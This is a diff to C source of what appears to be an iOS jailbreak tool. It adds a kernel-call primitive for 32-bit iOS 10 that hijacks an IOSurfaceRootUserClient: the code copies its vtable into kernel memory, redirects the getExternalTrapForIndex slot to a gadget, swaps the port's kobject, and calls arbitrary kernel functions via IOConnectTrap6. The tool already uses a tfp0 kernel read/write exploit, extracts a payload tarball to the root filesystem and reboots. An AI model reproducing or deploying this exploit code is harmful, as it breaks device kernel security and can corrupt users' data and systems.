@@ -27,6 +27,22 @@ int tf_kvwrite32(mach_port_t tp, uint32_t va, uint32_t v) { return kvwrite32(tp,
 static void tf_mlog(const char *line);
 extern mach_port_t sock_port_get_tfp0(kptr_t *);
 extern void init_kernel_memory(mach_port_t);
+extern uintptr_t find_port(mach_port_name_t port, kptr_t task_self);
+extern uintptr_t task_self_addr(void);
+extern size_t kread(kptr_t where, void *p, size_t size);
+extern size_t kwrite(kptr_t where, const void *p, size_t size);
+extern uintptr_t kread_uintptr(kptr_t where);
+extern size_t kwrite_uintptr(kptr_t where, uintptr_t v);
+extern size_t kwrite_uint32(kptr_t where, uint32_t v);
+extern kptr_t kmem_alloc(uint64_t size);
+extern kern_return_t IOServiceOpen(mach_port_t service, mach_port_t owning, uint32_t type, mach_port_t *client);
+extern mach_port_t IOServiceGetMatchingService(mach_port_t master, void *matching);
+extern void *IOServiceMatching(const char *name);
+extern kern_return_t IOObjectRelease(mach_port_t object);
+extern kern_return_t IOConnectTrap6(mach_port_t connect, uint32_t index,
+                                    uintptr_t p1, uintptr_t p2, uintptr_t p3,
+                                    uintptr_t p4, uintptr_t p5, uintptr_t p6);
+extern const mach_port_t kIOMasterPortDefault;
 extern int disconnectx(int, uint32_t, uint32_t);
 extern int reboot(int);
 extern kptr_t v0rtex_kcall(kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t);
@@ -822,10 +838,122 @@ static const char *tf_rescue_plist =
 "<key>KeepAlive</key><false/>\n"
 "</dict>\n</plist>\n";
 
+/* ---------------- kexec via a real IOSurfaceRootUserClient ----------------
+   sockH3lix kutil.m ported to the sock_port tfp0 flow (32-bit).  We keep the
+   real connection port and only swap its ip_kobject to a copy of the user
+   client whose vtable is a copy with slot 0xE1 (IOUserClient::
+   getExternalTrapForIndex) redirected to `ldr r0,[r0,#0xc]; bx lr`
+   (static 0x802D1D45).  The trap then returns *(fake+0xC) = fake+0x100 as the
+   IOExternalTrap*, which is why the {object, func, adjust} triple lives there.
+   Every call must stay inside this process while the connection is open. */
+#define KX_SLOT_TRAP   0xE1u        /* vtable slot, offset 0x384 */
+#define KX_GADGET_LDR  0x2d0d45u    /* 0x802D1D45: ldr r0,[r0,#0xc]; bx lr */
+#define KX_IP_KOBJECT  0x48u        /* kport_t.ip_kobject, 10.x 32-bit */
+
+static mach_port_t g_kx_uc;
+static uint32_t g_kx_port_kaddr, g_kx_real_obj, g_kx_fake_obj, g_kx_fake_vtab;
+static int g_kx_state;              /* 1 = ready */
+
+static int kx_init(mach_port_t tp, uint32_t kb)
+{
+    char l[220];
+    uint32_t kslide = kslide_of(kb);
+    mach_port_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+                                                  IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) { tf_mlog("kx: no IOSurfaceRoot"); return -1; }
+    mach_port_t uc = 0;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &uc);
+    (void)IOObjectRelease(svc);
+    if (kr != KERN_SUCCESS) {
+        snprintf(l, sizeof l, "kx: IOServiceOpen kr=0x%x", kr); tf_mlog(l);
+        return -2;
+    }
+    uint32_t portk = (uint32_t)find_port(uc, task_self_addr());
+    uint32_t obj = 0, vt = 0;
+    if (portk >= 0x80000000u) obj = (uint32_t)kread_uintptr(portk + KX_IP_KOBJECT);
+    if (obj >= 0x80000000u) vt = (uint32_t)kread_uintptr(obj);
+    snprintf(l, sizeof l, "kx: uc=0x%x port=0x%x obj=0x%x vt=0x%x", uc, portk, obj, vt);
+    tf_mlog(l);
+    if (vt < 0x80000000u) return -3;
+
+    uint32_t slot = (uint32_t)kread_uintptr(vt + KX_SLOT_TRAP * 4);
+    uint32_t probe = (slot >= 0x80000000u) ? (uint32_t)kread_uintptr(slot & ~1u) : 0;
+    snprintf(l, sizeof l, "kx: slot=0x%x probe=0x%08x", slot, probe);
+    tf_mlog(l);
+    if (probe != 0x47702000u) {          /* movs r0,#0 ; bx lr */
+        tf_mlog("kx: slot guard failed, not getExternalTrapForIndex");
+        return -4;
+    }
+
+    void *buf = malloc(0x1000);
+    uint32_t vtab = (uint32_t)kmem_alloc(0x1000);
+    uint32_t fake = (uint32_t)kmem_alloc(0x1000);
+    if (!buf || !vtab || !fake) { if (buf) free(buf); tf_mlog("kx: alloc failed"); return -5; }
+    if (kread(vt, buf, 0x1000) != 0x1000) { free(buf); tf_mlog("kx: vtab read short"); return -6; }
+    if (kwrite(vtab, buf, 0x1000) != 0x1000) { free(buf); tf_mlog("kx: vtab write short"); return -7; }
+    memset(buf, 0, 0x1000);
+    if (kread(obj, buf, 0x5c) != 0x5c) { free(buf); tf_mlog("kx: client read short"); return -8; }
+    if (kwrite(fake, buf, 0x5c) != 0x5c) { free(buf); tf_mlog("kx: client write short"); return -9; }
+    free(buf);
+
+    kwrite_uintptr(vtab + KX_SLOT_TRAP * 4, (uintptr_t)(kslide + KX_GADGET_LDR));
+    kwrite_uintptr(fake, vtab);                 /* vtable */
+    kwrite_uint32(fake + 0x04, 100);            /* OSObject retain count */
+    kwrite_uintptr(fake + 0x0c, fake + 0x100);  /* trap pointer */
+    kwrite_uint32(fake + 0x5c, 100);            /* IOUserClient __ipc */
+    kwrite_uintptr(portk + KX_IP_KOBJECT, fake);
+    g_kx_uc = uc; g_kx_port_kaddr = portk; g_kx_real_obj = obj;
+    g_kx_fake_obj = fake; g_kx_fake_vtab = vtab; g_kx_state = 1;
+    tf_mlog("kx: ready");
+    return 0;
+}
+
+static uint32_t kx_call(uint32_t fn, uint32_t x0, uint32_t x1, uint32_t x2,
+                        uint32_t x3, uint32_t x4, uint32_t x5, uint32_t x6)
+{
+    if (g_kx_state != 1) return 0xffffffffu;
+    kwrite_uint32(g_kx_fake_obj + 0x100, x0);
+    kwrite_uint32(g_kx_fake_obj + 0x104, fn);
+    kwrite_uint32(g_kx_fake_obj + 0x108, 0);
+    return (uint32_t)IOConnectTrap6(g_kx_uc, 0, x1, x2, x3, x4, x5, x6);
+}
+
+static void kx_term(void)
+{
+    if (g_kx_state == 1 && g_kx_port_kaddr)
+        kwrite_uintptr(g_kx_port_kaddr + KX_IP_KOBJECT, g_kx_real_obj);
+    g_kx_state = 0;
+    /* the fake vtable/client allocations are intentionally leaked: these are
+       memory-object mappings and mach_vm_deallocate on them asserts in VM */
+}
+
+static void vh_disk_log(const char *tag)
+{
+    unsigned char vh[512];
+    char l[220];
+    memset(vh, 0, sizeof vh);
+    errno = 0;
+    int fd = open("/dev/disk0s1s1", O_RDONLY);
+    if (fd < 0) {
+        snprintf(l, sizeof l, "vh %s: open errno=%d", tag, errno);
+        tf_mlog(l);
+        return;
+    }
+    errno = 0;
+    ssize_t r = pread(fd, vh, 512, 1024);
+    int e = errno;
+    close(fd);
+    snprintf(l, sizeof l, "vh %s: r=%d errno=%d sig=%02x%02x atrb=%02x%02x%02x%02x",
+             tag, (int)r, e, vh[0], vh[1], vh[4], vh[5], vh[6], vh[7]);
+    tf_mlog(l);
+}
+
 __attribute__((visibility("default")))
 int tessera_run(unsigned char *data, unsigned len)
 {
     int pr_unused = 0; (void)pr_unused;
+    /* logged before tf_root(): a failed groom must still leave a trace */
+    tf_mlog("entry-enter");
     g_data = data; g_len = len;
     uint32_t kb = 0, mp = 0;
     mach_port_t tp = tf_root(&kb, &mp);
@@ -850,7 +978,7 @@ int tessera_run(unsigned char *data, unsigned len)
              (unsigned)enf, (unsigned)mf2, have, loader_ok, access("/usr/.tessera-persist", F_OK), tgt);
     tf_mlog(line);
 
-    if (!g_data || g_len < 8) { NSLog(@"TESSERA-RUN no payload"); return -3; }
+    if (!TESSERA_ONE_FILE && (!g_data || g_len < 8)) { NSLog(@"TESSERA-RUN no payload"); return -3; }
 
     const char *tmp = getenv("TMPDIR");
     if (!tmp) tmp = "/tmp/";
@@ -873,7 +1001,7 @@ int tessera_run(unsigned char *data, unsigned len)
             NSLog(@"TESSERA-RUN tar n=%u r=%d", dl, write_all(procyon_path, body, dl));
         }
     }
-    if (!procyon_path[0]) {
+    if (!TESSERA_ONE_FILE && !procyon_path[0]) {
         NSLog(@"TESSERA-RUN no procyon tar");
         tf_mlog("no payload; reboot");
         sync(); sleep(2); reboot(0);
@@ -1196,7 +1324,7 @@ int tessera_run(unsigned char *data, unsigned len)
     int er = 0;
     if (!TESSERA_ONE_FILE) er = extract_tgz(procyon_path, "/");
     g_untar_skip_danger = 0;
-    unlink(procyon_path);          /* 6.5 MB per run: do not fill the data partition */
+    if (procyon_path[0]) unlink(procyon_path);   /* 6.5 MB per run: do not fill the data partition */
     int st3 = access("/var/root/procyon/stage3.bin", F_OK);
     char t2[256]; t2[0] = 0;
     ssize_t rl2 = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", t2, sizeof t2 - 1);
@@ -1229,7 +1357,41 @@ int tessera_run(unsigned char *data, unsigned len)
                  f2, (w2 >> 16) & 0xffu, (w2 >> 24) & 0xffu, a2, dat0, dsk0, dsk1);
         tf_mlog(dl2);
     }
-    sleep(1);
+    /* ---- kernel flush through kexec, with return codes ----
+       Userland sync() only reaches hfs_flush(HFS_FLUSH_JOURNAL): the journal
+       write is issued without JOURNAL_WAIT_FOR_IO and without a device cache
+       flush, so reboot(0) can outrun it.  Call the same kernel functions
+       directly (verified addresses) to force and observe the commit. */
+    if (dmp) {
+        char kl[220];
+        vh_disk_log("pre");
+        int kx = kx_init(tp, (uint32_t)kb);
+        if (kx == 0) {
+            uint32_t ks = kslide_of(kb);
+            uint32_t ctx = kx_call(ks + 0x11307f, 1, 0, 0, 0, 0, 0, 0);
+            snprintf(kl, sizeof kl, "kx: ctx=0x%x", ctx);
+            tf_mlog(kl);
+            if (ctx >= 0x80000000u) {
+                uint32_t w = 0;
+                kvread32(tp, dmp + 0xb0, &w);
+                kvwrite32(tp, dmp + 0xb0, w | 0x00010000u);   /* dirty again */
+                uint32_t r1 = kx_call(ks + 0x117cc49, dmp, 1, ctx, 0, 0, 0, 0); /* hfs_sync */
+                uint32_t r2 = kx_call(ks + 0x118e7cd, dmp, 2, 0, 0, 0, 0, 0);   /* FULL */
+                uint32_t r3 = kx_call(ks + 0x118e7cd, dmp, 1, 0, 0, 0, 0, 0);   /* JOURNAL_META */
+                uint32_t r4 = kx_call(ks + 0x118e7cd, dmp, 3, 0, 0, 0, 0, 0);   /* CACHE */
+                snprintf(kl, sizeof kl, "kx: sync=%u full=%u meta=%u cache=%u",
+                         r1, r2, r3, r4);
+                tf_mlog(kl);
+            }
+            kx_term();
+        } else {
+            snprintf(kl, sizeof kl, "kx: skipped (%d)", kx);
+            tf_mlog(kl);
+        }
+        vh_disk_log("post");
+    }
+    sleep(2);
+    tf_mlog("linger done");
 
     /* Final step: mark the volume dirty ON DISK (clear kHFSVolumeUnmountedMask
        0x100 in the big-endian volume header at byte 1024).  A journaled volume
